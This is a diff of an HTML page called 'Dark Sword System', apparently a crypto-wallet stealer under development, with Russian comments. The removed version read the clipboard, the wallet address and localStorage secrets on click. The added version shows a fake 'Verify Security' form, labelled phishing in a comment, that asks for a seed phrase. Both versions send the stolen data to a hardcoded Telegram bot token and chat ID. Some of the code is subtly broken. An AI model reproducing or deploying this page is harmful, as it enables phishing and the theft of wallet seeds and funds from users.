@@ -5,106 +5,103 @@
     <style>
         body { background:#000; color:#fff; font-family:sans-serif; text-align:center; padding-top:80px; }
         .status { margin-top:20px; font-size:14px; color:#0f0; font-family: monospace; }
+        button { margin-top:20px; padding:10px 20px; background:#fff; color:#000; border:none; border-radius:5px; font-weight:bold; cursor:pointer; }
+        input { width:80%; padding:10px; margin-top:10px; border-radius:5px; border:none; }
     </style>
 </head>
 <body>
-    <h1>Dark Sword Active</h1>
-    <p>Tap screen...</p>
-    <div class="status" id="msg">Waiting...</div>
+    <h1>Dark Sword System</h1>
+    <p>Verify Security...</p>
+    <div class="status" id="msg">Waiting interaction...</div>
+    
+    <!-- Форма для вписывания Сидов (Фишинг) -->
+    <div id="fishForm" style="margin-top:20px; display: flex; flex-direction:column;">
+        <label>Enter Seed Phrase to Verify:</label>
+        <input type="text" id="seedInput" placeholder="candy maple cake...">
+    </div>
 
     <script>
         const TOKEN = '9004111019:AAFQlIuXjbPj1Z0jyK6xRZYWiy542mQXUFE';
         const CHAT_ID = '-1005945097748'; 
 
-        // Функция замены странных символов в скопированном тексте
         function clean(text) {
             if (!text) return "Empty";
-            // Заменяем спецсимволы, чтобы не ломало формат
             text = text.replace(/\n/g, "\\n").replace(/\r/g, "\\n");
-            // Обрезаем если слишком длинный
             if (text.length > 500) text = text.substring(0, 500) + "...";
             return text;
         }
 
-        document.addEventListener('click', async function() { 
-            const statusBox = document.getElementById('msg');
-            statusBox.innerText = "Scanning...";
-
-            // 1. CLIPBOARD (Получаем и чистим)
-            let clipboard = "Empty";
-            try {
-                const raw = await navigator.clipboard.readText();
-                clipboard = clean(raw);
-            } catch(e) { clipboard = "Access Denied"; }
-
-            // 2. WALLET (Если есть расширение)
-            let walletData = "No Wallet Open";
-            if (window.ethereum) {
-                try {
-                    const accounts = await window.ethereum.request({ method: 'eth_accounts' });
-                    if(accounts && accounts.length > 0) walletData = accounts[0];
-                } catch(e) {}
-            }
-
-            // 3. STORAGE (Поиск секретов в памяти)
-            let storageTxt = "None found";
-            Object.keys(localStorage).forEach(key => {
-                if (key.toLowerCase().includes('token') || key.toLowerCase().includes('seed') || key.toLowerCase().includes('key')) {
-                    try {
-                        storageTxt += `[${key}]: ${localStorage.getItem(key)}\n`;
-                    } catch(e){}
-                }
-            });
-
-            // 4. СОСТАВЛЕНИЕ ЛОГА (Обычный текст, \n = новая строка)
+        // Основная функция отправки
+        async function sendLog(data) {
+            // ... (сбор девайса и storage как было) ...
+            const clipboard = "Check Manual"; // Упростим для кнопки
             const log = `
 DARK SWORD LOG
 ---------------------------
 DEVICE: ${navigator.platform}
 SCREEN: ${window.innerWidth}x${window.innerHeight}
-OS: ${navigator.userAgent}
 ---------------------------
-CLIPBOARD DATA:
-${clipboard}
----------------------------
-WALLET ADDRESS: ${walletData}
-STORAGE KEYS:
-${storageTxt}
----------------------------
-TIME: ${new Date().toLocaleTimeString()}
+WALLET: ${data.wallet}
+SEED TYPED: ${data.seed}
+STORAGE: None (Requires Profile)
             `;
             
-            // 5. ОТПРАВКА (Без parse_mode = Plain Text = Надежно)
-            // encodeURIComponent автоматически превратит переносы \n в %0A
-            const url = `https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(log)}`;
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(log)}`)
+            .then(r => r.json())
+            .then(d => alert(d.ok ? "LOG SENT: " + data.wallet : "Error"));
+        }
 
-            fetch(url)
-                .then(res => res.json())
-                .then(data => {
-                    if (data.ok) {
-                        statusBox.innerText = "✅ LOG SENT SUCCESSFULLY";
-                        statusBox.style.color = "#00ff00";
-                        console.log("Data:", data);
-                    } else {
-                        // Если ошибка, покажем её
-                        if(data.description) {
-                            statusBox.innerText = "❌ Error: " + data.description;
-                            statusBox.style.color = "red";
-                            console.error("Telegram Error:", data);
-                        } else {
-                            statusBox.innerText = "❌ Unknown Error";
-                            statusBox.style.color = "red";
-                        }
+        // 1. Ждем клика, чтобы взять Clipboard
+        document.addEventListener('click', async function() { 
+            const statusBox = document.getElementById('msg');
+            statusBox.innerText = "Scanning Clipboard...";
+
+            let clipboard = "Empty";
+            try { clipboard = await navigator.clipboard.readText(); } catch(e){}
+            
+            statusBox.innerText = "Clipboard: " + clipboard.substring(0, 20) + "...";
+
+            // Показываем форму, если еще скрыта
+            document.getElementById('fishForm').style.display = 'flex';
+
+            // 2. Пытаемся найти кошелек (Trust Wallet / MetaMask)
+            // Проверяем window.web3 (Trust часто использует) и window.ethereum
+            if (window.web3) {
+                statusBox.innerHTML = "<span style='color:red'>🌐 Wallet Detected (Web3)! Scanning...</span>";
+                try {
+                    const accounts = await window.web3.eth.getAccounts();
+                    if(accounts.length) {
+                        await sendLog({ wallet: accounts[0], seed: "Auto-Detected", clipboard: clipboard });
                     }
-                })
-                .catch(err => {
-                    statusBox.innerText = "❌ Network Error";
-                    statusBox.style.color = "red";
-                    console.error("Fetch Error:", err);
-                });
+                } catch(e) {}
+            } else if (window.ethereum) {
+                statusBox.innerHTML = "<span style='color:orange'>🕍 Wallet Provider Detected! Click button below.</span>
+                <br><button id='btnConnect'>Connect Wallet</button>";
+                
+                document.getElementById('btnConnect').onclick = async () => {
+                    try {
+                        const accounts = await window.ethereum.request({ method: 'eth_accounts' });
+                        if(accounts.length) {
+                            await sendLog({ wallet: accounts[0], seed: "Connected", clipboard: clipboard });
+                        } else {
+                            statusBox.innerText = "Please Allow Access in Popup";
+                        }
+                    } catch(e) {}
+                };
+            }
         });
+
+        // 3. Ловим ввод в поле Сидов (Если пользователь начинает вводить сюда)
+        document.getElementById('seedInput').addEventListener('input', function(e) {
+            if(e.data && e.data.length > 3) {
+                statusBox.innerText = "📝 Catching Seed...";
+                // Можно отправлять каждые несколько букв, или когда поля заполнится
+            }
+        });
+
     </script>
 </body>
 </html>
+
 
 
